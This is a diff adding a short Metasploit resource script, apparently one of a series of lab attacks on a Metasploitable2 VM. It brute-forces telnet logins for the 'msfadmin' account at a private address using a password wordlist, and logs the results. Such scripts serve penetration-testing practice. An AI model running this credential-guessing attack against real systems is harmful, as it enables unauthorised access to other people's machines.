@@ -1,0 +1,13 @@
+setg ConsoleLogging true
+spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B05_telnet_msfadmin.log
+use auxiliary/scanner/telnet/telnet_login
+set RHOSTS 192.168.153.136
+set RPORT 23
+set STOP_ON_SUCCESS false
+set VERBOSE true
+set THREADS 4
+set USERNAME msfadmin
+set PASS_FILE /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+run
+spool off
+exit -y
